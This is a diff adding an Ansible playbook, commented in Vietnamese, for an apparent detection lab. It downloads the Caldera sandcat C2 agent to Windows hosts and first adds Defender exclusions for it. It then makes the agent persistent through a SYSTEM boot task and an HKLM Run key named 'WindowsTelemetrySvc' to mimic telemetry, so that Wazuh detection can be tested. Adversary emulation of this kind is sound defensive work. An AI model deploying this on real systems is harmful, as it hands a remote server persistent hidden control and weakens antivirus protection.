@@ -1,0 +1,110 @@
+---
+# Windows: tải sandcat.exe từ Caldera, set 2 cơ chế persistence:
+#   (1) Scheduled Task on boot (SYSTEM)        — T1053.005
+#   (2) HKLM\...\Run registry entry            — T1547.001
+# 2 cơ chế độc lập để Wazuh detect được nhiều persistence techniques.
+
+- name: Đảm bảo C:\Users\Public tồn tại
+  win_file:
+    path: 'C:\Users\Public'
+    state: directory
+  tags: [persistent]
+
+# Defender exclusion PHẢI add trước khi tải binary (nếu không Defender quarantine giữa
+# chừng download). Real-time monitoring đã off ở role windows-endpoint nhưng cloud
+# signature / Tamper Protection vẫn có thể tác động.
+- name: Defender exclusion cho path sandcat (lab only) — chạy TRƯỚC download
+  win_shell: |
+    Add-MpPreference -ExclusionPath "C:\Users\Public" -ErrorAction SilentlyContinue
+    Add-MpPreference -ExclusionProcess "sandcat.exe" -ErrorAction SilentlyContinue
+  failed_when: false
+  tags: [persistent, defender]
+
+- name: Check sandcat.exe đã tải chưa (validate PE header, không chỉ stat)
+  win_shell: |
+    if (-not (Test-Path 'C:\Users\Public\sandcat.exe')) { Write-Output 'MISSING'; exit 0 }
+    $bytes = [System.IO.File]::ReadAllBytes('C:\Users\Public\sandcat.exe')
+    if ($bytes.Length -lt 1000000) { Write-Output "BAD_SIZE:$($bytes.Length)"; exit 0 }
+    if ($bytes[0] -ne 77 -or $bytes[1] -ne 90) { Write-Output 'BAD_PE'; exit 0 }
+    Write-Output 'OK'
+  register: sandcat_state
+  changed_when: false
+  tags: [persistent]
+
+# curl --fail để exit non-zero khi Caldera trả 4xx/5xx (compile lỗi, agent gen fail).
+# Caldera lần đầu compile sandcat mất 30-60s, retry 3 lần với delay 30s.
+- name: Curl sandcat.go từ Caldera /file/download (Windows build)
+  win_command: >-
+    curl.exe -sk --fail --max-time 120 -X POST
+    -H "file:sandcat.go"
+    -H "platform:windows"
+    -H "server:http://{{ caldera_server_ip }}:8888"
+    -o C:\Users\Public\sandcat.exe
+    http://{{ caldera_server_ip }}:8888/file/download
+  register: sandcat_curl
+  retries: 3
+  delay: 30
+  until: sandcat_curl.rc == 0
+  when: sandcat_state.stdout_lines[0] != 'OK'
+  tags: [persistent]
+
+- name: Verify sandcat.exe là PE valid sau download
+  win_shell: |
+    $bytes = [System.IO.File]::ReadAllBytes('C:\Users\Public\sandcat.exe')
+    if ($bytes.Length -lt 1000000) { throw "sandcat.exe size = $($bytes.Length) bytes (expected ~12MB) — Caldera trả body lỗi" }
+    if ($bytes[0] -ne 77 -or $bytes[1] -ne 90) { throw "sandcat.exe không phải PE valid (header=$($bytes[0]),$($bytes[1])) — file tải về là HTML/JSON error" }
+    Write-Output "PE valid, size=$($bytes.Length)"
+  changed_when: false
+  tags: [persistent]
+
+# ─── Persistence #1: Scheduled Task on boot ──────────────────
+- name: Schedule sandcat on boot (SYSTEM)
+  win_scheduled_task:
+    name: SandcatPersistence
+    description: Lab persistent C2 agent (simulated long-term infection)
+    actions:
+      - path: 'C:\Users\Public\sandcat.exe'
+        arguments: '-server http://{{ caldera_server_ip }}:8888 -group red'
+    triggers:
+      - type: boot
+    username: SYSTEM
+    state: present
+    enabled: yes
+  tags: [persistent]
+
+# ─── Persistence #2: HKLM Run key ────────────────────────────
+- name: Add HKLM Run entry cho sandcat (logon-based persistence)
+  win_regedit:
+    path: HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+    name: WindowsTelemetrySvc
+    data: 'C:\Users\Public\sandcat.exe -server http://{{ caldera_server_ip }}:8888 -group red'
+    type: string
+  tags: [persistent]
+
+# ─── Start ngay (không đợi reboot) ──────────────────────────
+# KHÔNG dùng Start-Process trong win_shell — child process bị orphan khi WinRM
+# session close, không reliable. Thay vì đó, kích Scheduled Task chạy ngay 1 lần
+# (task đã set trigger=boot ở trên, ta dùng schtasks /run để fire ngoài lịch).
+- name: Check sandcat process đã chạy chưa
+  win_shell: |
+    if (Get-Process sandcat -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+  register: sandcat_running
+  failed_when: false
+  changed_when: false
+  tags: [persistent]
+
+- name: Kick Scheduled Task ngay để start sandcat (đỡ phải reboot)
+  win_command: schtasks /Run /TN SandcatPersistence
+  when: sandcat_running.rc != 0
+  tags: [persistent]
+
+- name: Đợi sandcat process xuất hiện
+  win_shell: |
+    if (Get-Process sandcat -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+  register: sandcat_post
+  retries: 12
+  delay: 5
+  until: sandcat_post.rc == 0
+  changed_when: false
+  failed_when: sandcat_post.rc != 0
+  tags: [persistent]
